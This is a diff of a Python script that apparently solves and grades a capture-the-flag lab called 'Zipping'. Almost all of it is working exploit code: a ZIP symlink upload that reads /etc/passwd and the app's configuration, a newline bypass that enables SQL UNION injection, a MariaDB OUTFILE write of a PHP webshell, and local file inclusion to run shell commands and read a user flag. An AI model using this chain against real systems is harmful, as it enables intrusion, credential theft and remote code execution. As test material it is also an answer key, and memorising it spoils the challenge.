@@ -1,6 +1,5 @@
 #!/usr/bin/env python3
-"""Black-box attacker, restricted to the target HTTP endpoint only."""
-import hashlib
+"""Black-box HTTP client for the three real Zipping Challenge paths."""
 import io
 import os
 import re
@@ -12,13 +11,16 @@ import uuid
 import zipfile
 
 BASE = os.environ.get("TARGET_URL", "http://zipping-target:8080").rstrip("/")
-FLAG = os.environ["EXPECTED_USER_FLAG"]
-assert re.fullmatch(r"TTP\{[a-zA-Z0-9_]+\}", FLAG)
+FLAGS = {name: os.environ[f"EXPECTED_FLAG_{name[-2:]}"] for name in ("flag01", "flag02", "flag03")}
+assert all(re.fullmatch(r"TTP\{[a-z2-7]{16}\}", value) for value in FLAGS.values())
+assert len(set(FLAGS.values())) == 3
 opener = urllib.request.build_opener()
 
+
 def get(path):
-    with opener.open(BASE + path, timeout=20) as r:
-        return r.status, r.read().decode("utf-8", "replace")
+    with opener.open(BASE + path, timeout=20) as response:
+        return response.status, response.read().decode("utf-8", "replace")
+
 
 def upload_zip(name, data):
     boundary = "----zipping" + uuid.uuid4().hex
@@ -27,76 +29,80 @@ def upload_zip(name, data):
         'Content-Disposition: form-data; name="zip_file"; filename="' + name + '"\r\n'
         "Content-Type: application/zip\r\n\r\n"
     ).encode() + data + ("\r\n--" + boundary + "--\r\n").encode()
-    req = urllib.request.Request(BASE + "/upload.php", data=body, headers={
+    request = urllib.request.Request(BASE + "/upload.php", data=body, headers={
         "Content-Type": "multipart/form-data; boundary=" + boundary})
-    with opener.open(req, timeout=30) as r:
-        return r.status, r.read().decode("utf-8", "replace")
+    with opener.open(request, timeout=30) as response:
+        return response.status, response.read().decode("utf-8", "replace")
+
 
 def archive_with_symlink(target):
-    # A true Unix symlink stored in ZIP metadata; not a file containing a path.
-    out = io.BytesIO()
-    with zipfile.ZipFile(out, "w", compression=zipfile.ZIP_STORED) as archive:
+    output = io.BytesIO()
+    with zipfile.ZipFile(output, "w", compression=zipfile.ZIP_STORED) as archive:
         info = zipfile.ZipInfo("portfolio.pdf")
         info.create_system = 3
         info.external_attr = (stat.S_IFLNK | 0o777) << 16
         archive.writestr(info, target)
-    return out.getvalue()
+    return output.getvalue()
+
 
 def leak(target):
-    data = archive_with_symlink(target)
-    status, response = upload_zip("resume.zip", data)
-    assert status == 200, response
-    assert "uploaded successfully" in response, response[-1300:]
+    status, response = upload_zip("resume.zip", archive_with_symlink(target))
+    assert status == 200 and "uploaded successfully" in response, response[-1300:]
     match = re.search(r'href="(/uploads/[a-f0-9]{32}/portfolio\.pdf)"', response)
     assert match, response[-1000:]
     _, contents = get(match.group(1))
     return contents
 
-print("[1/10] Public shopping site and careers form")
+
+print("[1/12] Recon public watch shop and careers upload")
 _, home = get("/")
 assert "ZIPPING" in home and "/shop/" in home
 _, form = get("/upload.php")
 assert 'name="zip_file"' in form and "ZIP archive" in form
 
-print("[2/10] Real product detail retrieved from native MariaDB")
+print("[2/12] Confirm normal product records and PDF-only ZIP validation")
 _, item = get("/shop/index.php?page=product&id=1")
 assert "Classic Leather" in item
-_, missing = get("/shop/index.php?page=product&id=100")
-assert "Product does not exist!" in missing
-
-print("[3/10] Reject invalid uploaded document")
-invalid_data = io.BytesIO()
-with zipfile.ZipFile(invalid_data, "w") as archive:
+invalid = io.BytesIO()
+with zipfile.ZipFile(invalid, "w") as archive:
     archive.writestr("plain.txt", "not a PDF")
-_, rejected = upload_zip("resume.zip", invalid_data.getvalue())
+_, rejected = upload_zip("resume.zip", invalid.getvalue())
 assert "must have a .pdf extension" in rejected
 
-print("[4/10] Native Info-ZIP extraction of a Unix ZIP symlink")
+print("[3/12] Use a real Unix symlink in a ZIP archive")
 passwd = leak("/etc/passwd")
-assert "root:x:0:0:" in passwd, "Real symbolic-link file-read failed"
+assert "root:x:0:0:" in passwd
 
-print("[5/10] Leak authentic PHP application source through ZIP symlink")
+print("[4/12] Archive Exposure: read the real application configuration")
+config = leak("/var/www/html/shop/config.php")
+assert FLAGS["flag01"] in config
+assert "SHOP_DB_HOST" in config and "SHOP_DB_PASSWORD" in config
+print("PASS: Archive Exposure Flag retrieved from the actual PHP configuration")
+
+print("[5/12] Read the real vulnerable product query source")
 source = leak("/var/www/html/shop/product.php")
-assert "preg_match(" in source and 'SELECT * FROM products WHERE id' in source
+assert "preg_match(" in source and "SELECT * FROM products WHERE id" in source
 assert "PDO::FETCH_ASSOC" in source
 
-print("[6/10] PHP input filter rejects obvious injection")
+print("[6/12] Confirm the input filter rejects obvious SQL syntax")
 try:
     _, ordinary = get("/shop/index.php?" + urllib.parse.urlencode({
         "page": "product", "id": "100' UNION SELECT 1,2,3,4,5,6,7,8-- -1"
     }))
-except urllib.error.HTTPError as err:
-    ordinary = err.read().decode()
-assert "TIME IS EVERYTHING." in ordinary and "COLLECTION / WATCHES" not in ordinary, "Obvious injection unexpectedly succeeds"
+except urllib.error.HTTPError as error:
+    ordinary = error.read().decode()
+assert "TIME IS EVERYTHING." in ordinary and "COLLECTION / WATCHES" not in ordinary
 
-print("[7/10] Real multiline regex bypass with UNION query")
-injection = "\n100' UNION SELECT 1,0x5a495050494e475f554e494f4e,3,4,5,6,7,8-- -1"
+print("[7/12] Broken Query: use the newline bypass to query a hidden MariaDB record")
+expression = "(SELECT note FROM internal_notes WHERE id=1)"
+injection = "\n100' UNION SELECT 1," + expression + ",3,4,5,6,7,8-- -1"
 _, union = get("/shop/index.php?" + urllib.parse.urlencode({
     "page": "product", "id": injection
 }))
-assert "ZIPPING_UNION" in union, "PHP regex bypass or native MariaDB UNION failed"
+assert FLAGS["flag02"] in union
+print("PASS: Broken Query Flag retrieved from the real internal_notes table")
 
-print("[8/10] FILE privilege writes a real PHP file in shared /dev/shm")
+print("[8/12] Confirm the database FILE privilege with a real OUTFILE write")
 uid = uuid.uuid4().hex[:10]
 path = "/dev/shm/zipping-" + uid + ".php"
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
@@ -107,18 +113,23 @@ _, response = get("/shop/index.php?" + urllib.parse.urlencode({
 }))
 assert "Product does not exist!" in response or "Collection" in response
 
-print("[9/10] PHP LFI includes actual MariaDB-created webshell")
-url = "/shop/index.php?" + urllib.parse.urlencode({
-    "page": path[:-4], "cmd": "id"
-})
+print("[9/12] File to Execution: include the database-created PHP file through the real LFI")
+url = "/shop/index.php?" + urllib.parse.urlencode({"page": path[:-4], "cmd": "id"})
 _, command_output = get(url)
 assert "uid=33(www-data)" in command_output, command_output[-700:]
 
-print("[10/10] Web execution reaches per-instance user flag")
+print("[10/12] Verify execution is the ordinary Web service account")
+url = "/shop/index.php?" + urllib.parse.urlencode({"page": path[:-4], "cmd": "whoami"})
+_, whoami = get(url)
+assert "www-data" in whoami
+
+print("[11/12] Retrieve the final execution-stage Flag")
 url = "/shop/index.php?" + urllib.parse.urlencode({
     "page": path[:-4], "cmd": "cat /home/rektsu/user.txt"
 })
-_, flag_body = get(url)
-assert FLAG in flag_body, "Web-stage user Flag mismatch"
+_, final = get(url)
+assert FLAGS["flag03"] in final
+print("PASS: File to Execution Flag retrieved through PHP LFI as www-data")
 
-print("PASS: real Info-ZIP ZIP symlink -> PHP source -> filter-bypass MariaDB UNION/FILE -> real LFI -> Web Flag")
+print("[12/12] All three Challenge Flags were retrieved through their intended real attack paths")
+print("PASS: Archive Exposure -> Broken Query -> File to Execution")
